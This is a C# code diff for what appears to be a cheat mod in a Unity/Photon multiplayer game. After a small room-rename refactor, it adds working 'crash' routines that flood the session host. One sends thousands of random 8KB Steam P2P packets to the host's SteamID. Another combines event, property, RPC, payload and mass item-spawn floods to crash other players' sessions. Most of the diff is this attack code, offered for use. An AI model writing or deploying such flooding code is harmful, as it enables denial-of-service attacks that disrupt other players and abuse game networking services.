+                BindingFlags.Public | BindingFlags.NonPublic | BindingFlags.Instance);
+
+            if (nameField != null)
+            {
+                nameField.SetValue(PhotonNetwork.CurrentRoom, newName);
+                MainController.logger.LogInfo($"Room name changed to: {newName}");
+                Notification.Info("Room", "Room name changed!", NotificationDuration.med);
+            }
+            else
+            {
+                var nameProperty = roomType.GetProperty("Name",
                     BindingFlags.Public | BindingFlags.NonPublic | BindingFlags.Instance);
 
-                if (nameField != null)
+                if (nameProperty != null && nameProperty.CanWrite)
                 {
-                    nameField.SetValue(PhotonNetwork.CurrentRoom, newName);
+                    nameProperty.SetValue(PhotonNetwork.CurrentRoom, newName);
                     MainController.logger.LogInfo($"Room name changed to: {newName}");
-                    Notification.Info("Room", $"Room name changed!", NotificationDuration.med);
+                    Notification.Info("Room", "Room name changed!", NotificationDuration.med);
                 }
                 else
                 {
-                    // Альтернативный способ через свойство
-                    var nameProperty = roomType.GetProperty("Name",
-                        BindingFlags.Public | BindingFlags.NonPublic | BindingFlags.Instance);
-
-                    if (nameProperty != null && nameProperty.CanWrite)
-                    {
-                        nameProperty.SetValue(PhotonNetwork.CurrentRoom, newName);
-                        MainController.logger.LogInfo($"Room name changed to: {newName}");
-                        Notification.Info("Room", $"Room name changed!", NotificationDuration.med);
-                    }
-                    else
-                    {
-                        MainController.logger.LogError("Cannot change room name!");
-                    }
+                    MainController.logger.LogError("Cannot change room name!");
                 }
             }
-            catch (Exception ex)
+        }
+
+        // ============================================================
+        //  STEAM P2P FLOOD
+        // ============================================================
+        public static void CrashSteamP2PFlood()
+        {
+            if (!PhotonNetwork.InRoom)
             {
-                MainController.logger.LogError($"Change room name error: {ex.Message}");
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
+            }
+
+            StartCrash(SteamP2PFloodCoroutine(), "Steam P2P Flood");
+        }
+
+        private static IEnumerator SteamP2PFloodCoroutine()
+        {
+            var host = PhotonNetwork.MasterClient;
+            if (host == null)
+            {
+                MainController.logger.LogWarning("Master client is null");
+                StopAllCrashes();
+                yield break;
+            }
+
+            ulong hostSteamId = 0;
+            try { ulong.TryParse(host.UserId, out hostSteamId); }
+            catch { }
+
+            if (hostSteamId == 0)
+            {
+                MainController.logger.LogWarning("Host SteamID not found");
+                StopAllCrashes();
+                yield break;
+            }
+
+            var data = new byte[8192];
+            new System.Random().NextBytes(data);
+
+            IntPtr ptr = System.Runtime.InteropServices.Marshal.AllocHGlobal(data.Length);
+            System.Runtime.InteropServices.Marshal.Copy(data, 0, ptr, data.Length);
+
+            try
+            {
+                for (int i = 0; i < 5000; i++)
+                {
+                    if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                    try { SendP2POnce(hostSteamId, ptr, data.Length); }
+                    catch { }
+
+                    if (i % 50 == 0) yield return null;
+                }
+            }
+            finally
+            {
+                System.Runtime.InteropServices.Marshal.FreeHGlobal(ptr);
+            }
+
+            MainController.logger.LogInfo("💥 Steam P2P flood done");
+            StopAllCrashes();
+        }
+
+        private static void SendP2POnce(ulong steamId, IntPtr ptr, int size)
+        {
+            var identity = default(SteamNetworkingIdentity);
+            identity.SetSteamID(new CSteamID(steamId));
+
+            SteamNetworkingMessages.SendMessageToUser(ref identity, ptr, (uint)size, 8, 0);
+        }
+
+        // ============================================================
+        //  COMBINED HEAVY
+        // ============================================================
+        public static void CrashCombinedHeavy()
+        {
+            if (!PhotonNetwork.InRoom)
+            {
+                Notification.Error("Crash", "Not in room!", NotificationDuration.med);
+                return;
+            }
+
+            MainController.logger.LogInfo("🔥 Combined heavy started");
+            Notification.Info("Crash", "🔥 COMBINED HEAVY start", NotificationDuration.med);
+
+            IsCrashing = true;
+            var runner = GetRunner();
+
+            runner.StartCoroutine(EventFlood(IsMaster));
+            runner.StartCoroutine(PropertyFlood());
+            runner.StartCoroutine(BigPayloadFlood());
+
+            if (IsMaster)
+            {
+                runner.StartCoroutine(RpcFloodHost());
+                runner.StartCoroutine(InstantiateFloodRandom());
+            }
+            else
+            {
+                runner.StartCoroutine(RpcFloodClient());
+                runner.StartCoroutine(SteamP2PFloodCoroutine());
+            }
+        }
+
+        private static IEnumerator InstantiateFloodRandom()
+        {
+            var items = UnityEngine.Object.FindObjectsOfType<ItemInstance>();
+            if (items.Length == 0) yield break;
+
+            Item randomItem = items[UnityEngine.Random.Range(0, items.Length)].item;
+
+            for (int i = 0; i < 3000; i++)
+            {
+                if (!IsStillInGame()) { StopAllCrashes(); yield break; }
+
+                try
+                {
+                    Vector3 spawnPos = new Vector3(
+                        UnityEngine.Random.Range(-100f, 100f),
+                        UnityEngine.Random.Range(-20f, 20f),
+                        UnityEngine.Random.Range(-100f, 100f));
+
+                    if (Player.localPlayer != null)
+                    {
+                        Player.localPlayer.RequestCreatePickup(
+                            randomItem,
+                            new ItemInstanceData(Guid.NewGuid()),
+                            spawnPos,
+                            Quaternion.identity);
+                    }
+                }
+                catch { }
+
+                if (i % 20 == 0) yield return null;
             }
         }
     }
